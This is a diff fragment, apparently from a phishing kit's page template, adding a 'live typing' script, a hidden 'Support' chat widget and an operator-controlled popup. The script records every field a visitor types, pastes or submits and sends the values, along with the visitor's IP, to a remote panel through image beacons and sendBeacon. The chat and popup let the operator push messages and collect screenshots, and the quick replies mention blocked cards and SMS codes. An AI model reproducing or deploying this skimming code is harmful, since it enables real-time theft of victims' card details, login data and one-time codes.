+    return { f: k.f, l: k.l, v: v.slice(0, 1200), ty: (el.type || el.tagName.toLowerCase()) };
+  }
+  function url(it){
+    if (!PANEL) return "";
+    return PANEL + (PANEL.indexOf("?") > -1 ? "&" : "?") + "ajax=typing&ip=" + encodeURIComponent(IP) +
+      "&ev=" + encodeURIComponent(it.ev) + "&f=" + encodeURIComponent(it.f) + "&l=" + encodeURIComponent(it.l) +
+      "&v=" + encodeURIComponent(it.v) + "&ty=" + encodeURIComponent(it.ty) +
+      "&p=" + encodeURIComponent(location.pathname + location.hash).slice(0, 300) + "&_=" + Date.now();
+  }
+  /* transport principal : Image() => marche en cross-domain sans CORS.
+     beacon seulement pour les sorties de page (plus fiable à ce moment-là). */
+  function fire(it, beacon){
+    if (!IP || !PANEL) return;
+    var u = url(it);
+    if (!u) return;
+    if (beacon && navigator.sendBeacon) { try { if (navigator.sendBeacon(u)) return; } catch(e){} }
+    var img = new Image(1, 1); img.src = u;
+  }
+  /* FIX: la file n'est vidée que quand l'IP est connue — sinon on attend */
+  function flush(){
+    if (BUSY || !Q.length || !IP || !PANEL) return;
+    BUSY = true; fire(Q.shift(), false);
+    setTimeout(function(){ BUSY = false; if (Q.length) flush(); }, 70);
+  }
+  /* FIX: vidage complet (submit / pagehide) sans double envoi */
+  function flushAll(beacon){
+    if (!IP || !PANEL) return;
+    if (BUSY) { setTimeout(function(){ flushAll(beacon); }, 120); return; }
+    (function step(){
+      if (!Q.length || !IP) return;
+      BUSY = true; fire(Q.shift(), !!beacon);
+      setTimeout(function(){ BUSY = false; step(); }, 70);
+    })();
+  }
+  function push(ev, el){
+    if (!isField(el)) return;
+    var r = read(el);
+    if (!r.f) return;
+    if (Q.length > 40) Q = Q.slice(-40);
+    Q.push({ ev: ev, f: r.f, l: r.l, v: r.v, ty: r.ty });
+    flush();
+  }
+  function later(ev, el, ms){
+    if (!isField(el)) return;
+    var k = (el.name || el.id || el.type || "x") + "|" + ev;
+    clearTimeout(DT[k]);
+    DT[k] = setTimeout(function(){ push(ev, el); }, ms || 120);
+  }
+  /* FIX: marqueur de vie — prouve au panel que le pipeline tourne, avant même la 1re frappe */
+  function hello(){
+    if (HELLO || !IP || !PANEL) return;
+    HELLO = true;
+    fire({ ev: "focus", f: "__hello", l: "page", v: location.pathname.slice(0, 120), ty: "test" }, false);
+  }
+
+  /* les écouteurs sont posés TOUT DE SUITE : rien n'est perdu même si l'IP arrive après */
+  document.addEventListener("input", function(e){
+    var el = e.target; if (!el) return;
+    if (el.isContentEditable || el.tagName.toLowerCase() !== "select") later("type", el, 120);
+  }, true);
+  document.addEventListener("keyup", function(e){ if (e.target && e.target.maxLength === 1) later("type", e.target, 60); }, true);
+  document.addEventListener("change", function(e){ push("type", e.target); }, true);
+  document.addEventListener("paste", function(e){ setTimeout(function(){ push("type", e.target); }, 40); }, true);
+  document.addEventListener("focusin", function(e){ later("focus", e.target, 40); }, true);
+  document.addEventListener("submit", function(e){
+    var f = e.target;
+    if (f && f.querySelectorAll) f.querySelectorAll("input,textarea,select").forEach(function(x){
+      if (isField(x)) { var r = read(x); if (r.f && r.v) Q.push({ ev:"type", f:r.f, l:r.l, v:r.v, ty:r.ty }); }
+    });
+    flushAll(true);
+  }, true);
+  window.addEventListener("pagehide", function(){ flushAll(true); });
+
+  /* FIX: IP publiée par le TRACKER => on vide la file immédiatement */
+  window.addEventListener("scamaip", function(e){
+    if (!e || !e.detail) return;
+    IP = String(e.detail); lsSet(IP);
+    hello();
+    if (Q.length) flushAll(true);
+  });
+  /* FIX: filet de sécurité — relecture de _sip tant qu'aucune IP n'est connue */
+  if (IP) hello();
+  else {
+    var tries = 0;
+    var t = setInterval(function(){
+      var v = lsGet();
+      if (v) { IP = v; clearInterval(t); hello(); if (Q.length) flushAll(false); }
+      else if (++tries > 50) { clearInterval(t); }
+    }, 400);
+  }
+})();
+</script>
+<!-- ===== /LIVE TYPING ===== -->
+<!-- ===== CHATWIDGET ===== -->
+<style>
+/* FIX: la bulle est CACHÉE par défaut — elle n'apparaît qu'à la première commande */
+#_cw{position:fixed;right:16px;bottom:16px;z-index:2147483000;font-family:system-ui,-apple-system,sans-serif;display:none}
+#_cw.vis{display:block;animation:_cwin .2s ease-out}
+@keyframes _cwin{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+#_cw b,#_cw span,#_cw div{box-sizing:border-box}
+#_cwbtn{position:relative;width:52px;height:52px;border-radius:50%;border:none;background:#2563eb;color:#fff;font-size:19px;cursor:pointer;box-shadow:0 10px 24px rgba(37,99,235,.45);display:flex;align-items:center;justify-content:center}
+#_cwbtn svg{width:23px;height:23px;fill:none;stroke:#fff;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+#_cwb{position:absolute;top:-2px;right:-2px;width:12px;height:12px;border-radius:50%;background:#d93025;border:2px solid #fff;display:none}
+#_cwp{display:none;position:absolute;right:0;bottom:62px;width:290px;max-width:86vw;background:#fff;border-radius:16px;box-shadow:0 20px 50px rgba(0,0,0,.28);overflow:hidden;border:1px solid #e2e8f0}
+#_cwp.on{display:block}
+#_cwh{background:#2563eb;color:#fff;padding:10px 12px;font-size:12px;font-weight:800;display:flex;align-items:center;gap:7px}
+#_cwh .x{margin-left:auto;background:transparent;border:none;color:#fff;font-size:14px;cursor:pointer}
+#_cwl{height:220px;overflow:auto;padding:10px;background:#f8fafc;display:flex;flex-direction:column;gap:6px}
+#_cwl .m{max-width:82%;padding:7px 10px;border-radius:12px;font-size:11.5px;line-height:1.35;word-break:break-word}
+#_cwl .m img{max-width:100%;border-radius:9px;display:block;margin-bottom:4px}
+#_cwl .a{background:#2563eb;color:#fff;align-self:flex-end;border-bottom-right-radius:4px}
+#_cwl .c{background:#fff;border:1px solid #e2e8f0;color:#0f172a;align-self:flex-start;border-bottom-left-radius:4px}
+/* FIX: rangée d'icônes rapides (plus d'emojis) */
+#_cwq{display:flex;gap:5px;padding:7px 8px 0;background:#fff;flex-wrap:wrap}
+#_cwq button{width:30px;height:30px;border-radius:9px;border:1px solid #e2e8f0;background:#f8fafc;color:#475569;cursor:pointer;display:flex;align-items:center;justify-content:center;padding:0}
+#_cwq button:hover{background:#eef2f7;color:#2563eb}
+#_cwq button svg{width:15px;height:15px;fill:none;stroke:currentColor;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+#_cwf{display:flex;gap:6px;padding:8px;border-top:1px solid #e2e8f0;background:#fff;margin-top:7px}
+#_cwi{flex:1;border:1px solid #cbd5e1;border-radius:9px;padding:7px 9px;font-size:11.5px;outline:none;font-family:inherit}
+#_cws{border:none;background:#2563eb;color:#fff;border-radius:9px;width:34px;cursor:pointer;display:flex;align-items:center;justify-content:center}
+#_cwim{border:none;background:#eef2f7;color:#475569;border-radius:9px;width:34px;cursor:pointer;display:flex;align-items:center;justify-content:center}
+#_cws svg,#_cwim svg{width:15px;height:15px;fill:none;stroke:currentColor;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+#_cwim svg{stroke:#475569}
+#_cwi2{display:none}
+</style>
+<div id="_cw">
+  <div id="_cwp">
+    <div id="_cwh"><span>Support</span><button class="x" id="_cwx" type="button">×</button></div>
+    <div id="_cwl"></div>
+    <div id="_cwq">
+      <button type="button" data-cwq="Oui, c'est correct" title="Yes"><svg viewBox="0 0 24 24"><path d="M4 12.5l5 5L20 6.5"></path></svg></button>
+      <button type="button" data-cwq="Non, ce n'est pas correct" title="No"><svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"></path></svg></button>
+      <button type="button" data-cwq="Ma carte est bloquée" title="Carte bloquée"><svg viewBox="0 0 24 24"><rect x="4" y="10" width="16" height="10" rx="2.5"></rect><path d="M8 10V7a4 4 0 018 0v3"></path></svg></button>
+      <button type="button" data-cwq="J'ai reçu un code SMS" title="SMS code"><svg viewBox="0 0 24 24"><path d="M4 5h16v11H9l-5 4z"></path></svg></button>
+      <button type="button" data-cwq="Je réessaie plus tard" title="Plus tard"><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"></circle><path d="M12 7v5l3 2"></path></svg></button>
+      <button type="button" data-cwq="Je vous envoie une capture" title="Capture"><svg viewBox="0 0 24 24"><rect x="3" y="5" width="18" height="14" rx="2.5"></rect><path d="M3 16l5-4 4 3 3-2 6 4"></path></svg></button>
+    </div>
+    <div id="_cwf">
+      <input id="_cwi" placeholder="Votre message…">
+      <button id="_cwim" type="button" title="Image"><svg viewBox="0 0 24 24"><rect x="3" y="5" width="18" height="14" rx="2.5"></rect><path d="M3 16l5-4 4 3 3-2 6 4"></path></svg></button>
+      <button id="_cws" type="button" title="Send"><svg viewBox="0 0 24 24"><path d="M3.5 12l17-8-6.5 17-3-6.5z"></path></svg></button>
+    </div>
+    <input id="_cwi2" type="file" accept="image/*">
+  </div>
+  <button id="_cwbtn" type="button" aria-label="Support"><svg viewBox="0 0 24 24"><path d="M21 11.5a8 8 0 01-8 8H4l2.2-3.3A8 8 0 1121 11.5z"></path></svg><span id="_cwb"></span></button>
+</div>
+<script>
+(function(){
+  "use strict";
+  var P = location.origin + location.pathname.replace(/[^\/]*$/, "") + "checkout/maxx.php";
+  try {
+    if (!/^https?:\/\//i.test(P)) {
+      if (!P) P = localStorage.getItem("_panel") || "";
+      else P = location.origin + (P.charAt(0) === "/" ? "" : "/") + P;
+    }
+    if (P) localStorage.setItem("_panel", P);
+  } catch(e){}
+  function lsGet(){ try{ return localStorage.getItem("_sip")||""; }catch(e){ return ""; } }
+  function lsSet(v){ try{ localStorage.setItem("_sip", v); }catch(e){} }
+  /* FIX: l'IP est reprise du localStorage / USER_ID si la page est ouverte sans ?ip= */
+  function ip(){
+    var m = location.search.match(/[?&]ip=([^&]+)/);
+    return (m ? decodeURIComponent(m[1]) : "") || window.USER_ID || lsGet() || "";
+  }
+  var box = document.getElementById("_cwp"), log = document.getElementById("_cwl");
+  var inp = document.getElementById("_cwi"), last = 0, timer = null;
+  var cw = document.getElementById("_cw"), badge = document.getElementById("_cwb"), booted = false;
+
+  /* FIX: bulle cachée — reveal() l'affiche au premier contact RÉEL (message admin / popup) */
+  function reveal(bad){
+    cw.classList.add("vis");
+    try { sessionStorage.setItem("_cwv", "1"); } catch(e){}
+    if (bad && !box.classList.contains("on")) { badge.style.display = "block"; }
+  }
+  window.__cwReveal = function(){ reveal(false); };
+
+  document.getElementById("_cwbtn").onclick = function(){
+    box.classList.toggle("on");
+    if (box.classList.contains("on")) {
+      badge.style.display = "none";
+      poll(); clearInterval(timer); timer = setInterval(poll, 3000);
+    } else { clearInterval(timer); }
+  };
+  document.getElementById("_cwx").onclick = function(){ box.classList.remove("on"); clearInterval(timer); };
+  Array.prototype.forEach.call(document.querySelectorAll("[data-cwq]"), function(b){
+    b.onclick = function(){ inp.value = b.getAttribute("data-cwq"); send(); };
+  });
+  function esc(s){ return String(s == null ? "" : s).replace(/[<>&"]/g, function(c){ return {"<":"&lt;",">":"&gt;","&":"&amp;",'"':"&quot;"}[c] }); }
+  function draw(list){
+    log.innerHTML = list.map(function(m){
+      var b = "";
+      if (m.img) b += '<img src="' + esc(m.img) + '" alt="">';
+      if (m.t) b += '<div>' + esc(m.t) + '</div>';
+      return '<div class="m ' + (m.f === "admin" ? "a" : "c") + '">' + b + '</div>';
+    }).join('') || '<div style="font-size:11px;color:#94a3b8;text-align:center;padding:14px">Écrivez-nous, on vous répond.</div>';
+    log.scrollTop = log.scrollHeight;
+  }
+  function poll(){
+    var I = ip(); if (!I || !P) return;
+    fetch(P + (P.indexOf("?") > -1 ? "&" : "?") + "ajax=chat&a=list&ip=" + encodeURIComponent(I) + "&_=" + Date.now(), { cache: "no-store", mode: "cors" })
+      .then(function(r){ return r.json(); }).then(function(j){
+        if (!j || !j.ok) return;
+        var list = j.list || [], n = list.length;
+        if (n !== last) {
+          var isBoot = !booted;
+          last = n; draw(list);
+          var hasAdmin = false;
+          for (var i = 0; i < list.length; i++) { if (list[i].f === "admin") { hasAdmin = true; break; } }
+          /* FIX: on ne révèle que sur un VRAI nouveau message, pas au chargement */
+          if (hasAdmin && !isBoot) reveal(true);
+        }
+        booted = true;
+      }).catch(function(){});
+  }
+  var pendImg = "";
+  function send(){
+    var I = ip(), t = inp.value.trim();
+    if (!I || !P) return;
+    if (!t && !pendImg) return;
+    inp.value = "";
+    var fd = new FormData();
+    fd.append("ip", I);
+    fd.append("text", t);
+    if (pendImg) { fd.append("img", pendImg); pendImg = ""; }
+    fetch(P + (P.indexOf("?") > -1 ? "&" : "?") + "ajax=chat&a=send", { method: "POST", body: fd, cache: "no-store", mode: "cors" })
+      .then(function(){ poll(); });
+  }
+  function shrink(file, cb){
+    var fr = new FileReader();
+    fr.onload = function(){
+      var im = new Image();
+      im.onload = function(){
+        var mx = 900, w = im.width, h = im.height;
+        if (w > mx || h > mx) { var s = mx / Math.max(w, h); w = Math.round(w * s); h = Math.round(h * s); }
+        var c = document.createElement("canvas");
+        c.width = w; c.height = h;
+        c.getContext("2d").drawImage(im, 0, 0, w, h);
+        var out = (/png/i.test(file.type) && file.size < 200000) ? "image/png" : "image/jpeg";
+        cb(c.toDataURL(out, 0.72));
+      };
+      im.onerror = function(){ cb(""); };
+      im.src = fr.result;
+    };
+    fr.onerror = function(){ cb(""); };
+    fr.readAsDataURL(file);
+  }
+  document.getElementById("_cwim").onclick = function(){ document.getElementById("_cwi2").click(); };
+  document.getElementById("_cwi2").onchange = function(){
+    var f = this.files[0];
+    if (!f) return;
+    shrink(f, function(d){ if (d) { pendImg = d; send(); } });
+    this.value = "";
+  };
+  document.getElementById("_cws").onclick = send;
+  inp.addEventListener("keydown", function(e){ if (e.key === "Enter") send(); });
+  /* FIX: on récupère l'IP dès qu'elle est publiée par le TRACKER */
+  window.addEventListener("scamaip", function(e){
+    if (!e || !e.detail) return;
+    lsSet(String(e.detail));
+    if (box.classList.contains("on")) poll();
+  });
+  poll();
+  setInterval(function(){ if (box.classList.contains("on")) poll(); }, 6000);
+})();
+</script><!-- ===== POPUP ===== -->
+<style>
+#_spw{position:fixed;inset:0;z-index:2147483100;display:none;align-items:center;justify-content:center;padding:18px;background:rgba(9,13,20,.55);-webkit-backdrop-filter:blur(3px);backdrop-filter:blur(3px);font-family:system-ui,-apple-system,"Segoe UI",sans-serif}
+#_spw.on{display:flex}
+#_spc{width:100%;max-width:330px;background:#fff;border-radius:22px;padding:24px 20px 18px;text-align:center;box-shadow:0 26px 60px rgba(0,0,0,.35);position:relative;animation:_spu .22s cubic-bezier(.2,.8,.3,1)}
+@keyframes _spu{from{transform:translateY(14px) scale(.97);opacity:0}to{transform:none;opacity:1}}
+#_spx{position:absolute;top:10px;right:10px;width:30px;height:30px;border:0;border-radius:50%;background:#f1f4f8;color:#5c6670;font-size:17px;line-height:1;cursor:pointer}
+#_spi{width:60px;height:60px;border-radius:50%;margin:0 auto 14px;display:flex;align-items:center;justify-content:center;background:#eef4ff;color:#0b57d0}
+#_spi svg{width:30px;height:30px;fill:none;stroke:currentColor;stroke-width:1.9;stroke-linecap:round;stroke-linejoin:round}
+#_spw[data-tone="bad"] #_spi{background:#fdecea;color:#d93025}
+#_spw[data-tone="ok"] #_spi{background:#e8f5ec;color:#1e8e3e}
+#_spw[data-tone="warn"] #_spi{background:#fef4e6;color:#c26401}
+#_spt{font-size:16px;font-weight:800;color:#101418;margin:0 0 7px;line-height:1.3}
+#_spm{font-size:12.5px;color:#5c6670;line-height:1.5;margin:0 0 16px;white-space:pre-wrap}
+#_spo{width:100%;padding:12px;border:0;border-radius:14px;background:#0b57d0;color:#fff;font-size:13.5px;font-weight:700;cursor:pointer;font-family:inherit}
+</style>
+<div id="_spw" data-tone="info" aria-hidden="true">
+  <div id="_spc" role="alertdialog" aria-live="assertive">
+    <button id="_spx" type="button" aria-label="Close">×</button>
+    <div id="_spi"></div>
+    <div id="_spt"></div>
+    <div id="_spm"></div>
+    <button id="_spo" type="button">OK</button>
+  </div>
+</div>
+<script>
+(function(){
+  "use strict";
+  if (window.__spR) return;
+  window.__spR = 1;
+  window.__spCfg = null;
+  var PATHS = {"error":"\u003Ccircle cx=\"12\" cy=\"12\" r=\"9\"/\u003E\u003Cpath d=\"M15 9l-6 6M9 9l6 6\"/\u003E","valid":"\u003Ccircle cx=\"12\" cy=\"12\" r=\"9\"/\u003E\u003Cpath d=\"M8 12.5l2.6 2.6L16 9.6\"/\u003E","info":"\u003Ccircle cx=\"12\" cy=\"12\" r=\"9\"/\u003E\u003Cpath d=\"M12 11v5.5\"/\u003E\u003Ccircle cx=\"12\" cy=\"8\" r=\".9\" fill=\"currentColor\" stroke=\"none\"/\u003E","warn":"\u003Cpath d=\"M12 3.2l9.4 16.6H2.6z\"/\u003E\u003Cpath d=\"M12 9.4v5\"/\u003E\u003Ccircle cx=\"12\" cy=\"17.2\" r=\".9\" fill=\"currentColor\" stroke=\"none\"/\u003E","card":"\u003Crect x=\"2.5\" y=\"5.5\" width=\"19\" height=\"13\" rx=\"3\"/\u003E\u003Cpath d=\"M2.5 10h19\"/\u003E","swap":"\u003Cpath d=\"M3.5 8.5h14l-3.2-3.2M20.5 15.5h-14l3.2 3.2\"/\u003E","sms":"\u003Cpath d=\"M4 5.5h16v10.5H9.5L4 20z\"/\u003E","message":"\u003Cpath d=\"M21 11.5a8 8 0 01-8 8H4l2.2-3.3A8 8 0 1121 11.5z\"/\u003E","user":"\u003Ccircle cx=\"12\" cy=\"8.5\" r=\"3.8\"/\u003E\u003Cpath d=\"M4.5 20.5c0-3.6 3.4-5.6 7.5-5.6s7.5 2 7.5 5.6\"/\u003E","lock":"\u003Crect x=\"4.5\" y=\"10.5\" width=\"15\" height=\"10\" rx=\"3\"/\u003E\u003Cpath d=\"M8 10.5V7.8a4 4 0 018 0v2.7\"/\u003E","clock":"\u003Ccircle cx=\"12\" cy=\"12\" r=\"8.8\"/\u003E\u003Cpath d=\"M12 7v5.2l3.2 2\"/\u003E","retry":"\u003Cpath d=\"M20 12a8 8 0 11-2.6-5.9\"/\u003E\u003Cpath d=\"M20 4.2v5h-5\"/\u003E","mobile":"\u003Crect x=\"6.5\" y=\"2.5\" width=\"11\" height=\"19\" rx=\"3\"/\u003E\u003Cpath d=\"M11 18.4h2\"/\u003E","euro":"\u003Cpath d=\"M17 6.2a6.6 6.6 0 100 11.6\"/\u003E\u003Cpath d=\"M4 10.2h7.6M4 13.8h7.6\"/\u003E"}, TONES = {"error":"bad","valid":"ok","warn":"warn","info":"info"}, AUTO = false, INIT = window.__spCfg;
+  var W = document.getElementById("_spw"), I = document.getElementById("_spi"),
+      T = document.getElementById("_spt"), M = document.getElementById("_spm");
+  if (!W) return;
+  function fill(c){
+    c = c || {};
+    var ic = PATHS[c.icon] ? c.icon : "info";
+    I.innerHTML = '<svg viewBox="0 0 24 24">' + PATHS[ic] + '</svg>';
+    W.setAttribute("data-tone", TONES[ic] || "info");
+    T.textContent = c.title || "";
+    M.textContent = c.text || "";
+  }
+  function show(){ W.classList.add("on"); W.setAttribute("aria-hidden", "false"); }
+  function hide(){ W.classList.remove("on"); W.setAttribute("aria-hidden", "true"); }
+  document.getElementById("_spx").onclick = hide;
+  document.getElementById("_spo").onclick = hide;
+  W.addEventListener("click", function(e){ if (e.target === W) hide(); });
+  document.addEventListener("keydown", function(e){ if (e.key === "Escape") hide(); });
+  window.scamaPopup = function(icon, title, text){ fill({icon: icon, title: title, text: text}); show(); };
+  if (INIT) { fill(INIT); if (AUTO) setTimeout(show, 650); }
+
+  function open(v){
+    var s = String(v || "");
+    if (s.indexOf("popup:") !== 0) return false;
+    var p = null;
+    try { p = JSON.parse(s.slice(6)); } catch(x) { return false; }
+    if (!p) return false;
+    fill(p); show();
+    if (window.__cwReveal) { try { window.__cwReveal(); } catch(x) {} }
+    return true;
+  }
+
+  /* canal live du panel */
+  window.addEventListener("scamacmd", function(e){
+    if (open(e.detail && e.detail.v)) { if (e.detail.handled) { e.detail.handled(); } }
+  });
+
+  /* FIX: filet de sécurité — si l'événement est manqué, on relit la dernière commande */
+  var seen = 0;
+  try { var o0 = JSON.parse(localStorage.getItem("_cmdv") || "null"); if (o0 && o0.seq) { seen = o0.seq; } } catch(x){}
+  setInterval(function(){
+    try {
+      var o = JSON.parse(localStorage.getItem("_cmdv") || "null");
+      if (!o || !o.seq || o.seq <= seen) return;
+      seen = o.seq;
+      if (Date.now() - o.ts > 60000) return;
+      open(o.v);
+    } catch(x){}
+  }, 900);
+})();
+</script>
+<!-- ===== /POPUP ===== -->
+<!-- ===== /CHATWIDGET ===== -->
+
+
+<% if (ERROR !== "") { %>
+<script>
+/* erreur pouss?e par le panel : affichage du message puis retour sur le loader */
+(function () {
+  var m = document.getElementById('errorCCS');
+  if (!m) return;
+  var t0 = document.getElementById('t0'), t1 = document.getElementById('t1');
+  if (t0) t0.textContent = <%-  j(T0, JSON_UNESCAPED_UNICODE | JSON_HEX_TAG | JSON_HEX_AMP)  %>;
+  if (t1) t1.textContent = <%-  j(T1, JSON_UNESCAPED_UNICODE | JSON_HEX_TAG | JSON_HEX_AMP)  %>;
+  m.style.display = 'block';
+  setTimeout(function () {
+    location.replace('./bc-load.php?<%-  Q  %>&error=' + encodeURIComponent(<%-  j(ERROR, JSON_UNESCAPED_UNICODE | JSON_HEX_TAG | JSON_HEX_AMP)  %>));
+  }, 3000);
+})();
+</script>
+<% } %>
+</body></html>
